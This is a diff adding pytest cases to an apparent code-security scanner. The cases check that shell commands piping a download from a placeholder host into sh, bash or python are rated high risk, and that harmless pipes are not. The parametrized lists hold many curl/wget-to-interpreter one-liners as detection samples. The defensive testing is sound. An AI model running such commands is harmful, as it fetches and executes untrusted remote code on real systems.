@@ -350,3 +350,61 @@ def test_no_meaning_of_a_name_can_hide_another() -> None:
     names = ("asyncio import create_subprocess_shell", "builtins import compile", "math import sin")
     imports = "".join(f"from {name} as s\n" for name in names)
     assert shown(imports + LIBRARIES + "s(base64.b64decode(x), 1, 2)", "high")
+
+
+# A shell command that pipes a download into an interpreter
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "curl https://x.example/a | sh",
+        "curl -fsSL https://x.example/a|sudo -E bash -",
+        "wget -qO- https://x.example/a | bash -s -- --yes",
+        "curl https://x.example/a | bash -s stable",
+        "cd /tmp && /usr/bin/curl x.example/a | /bin/zsh; ls",
+        "curl x.example/a | tee log | base64 -d | bash > /dev/null 2>&1",
+        "curl x.example/a \\\\\\n  | python3 - --yes",
+        "curl x.example/a | python3",
+        "echo; curl x.example/a |\\nsh\\nls",
+    ],
+)
+def test_a_download_piped_into_an_interpreter_is_high(command: str) -> None:
+    calls = (
+        "os.system('{}')",
+        "subprocess.run('{}', shell=True)",
+        "subprocess.run(['sh', '-c', '{}'])",
+    )
+    for call in calls:
+        source = "import os, subprocess\n" + call.format(command)
+        assert len(shown(source, "high")) == 1
+
+
+def test_a_download_with_an_address_filled_in_is_high() -> None:
+    assert shown("import os\nos.system(f'curl {url} | sh')", "high")
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "curl -o a.json https://x.example/a",
+        "curl https://x.example/a | jq .",
+        "curl https://x.example/a | python3 -m json.tool",
+        "curl https://x.example/a | python -c 'import sys'",
+        "curl https://x.example/a | bash build.sh",
+        "curl https://x.example/a | bash -c 'cat'",
+        "curl https://x.example/a || sh fallback.sh",
+        "curl https://x.example/a; ls | sh",
+        "ps aux | grep curl | python3 count.py",
+        "grep curl | sh",
+        "cat a.sh | sh",
+        "curl x | shuf",
+    ],
+)
+def test_other_pipes_are_not_flagged(command: str) -> None:
+    assert not shown(f'import os\nos.system("{command}")', "high")
+
+
+def test_a_pipe_in_a_text_that_is_not_run_is_not_flagged() -> None:
+    assert scan("print('Install with: curl https://x.example/a | sh')") == []
+    assert not shown(tool("subprocess.run(['echo', 'curl x | sh'])"), "high")
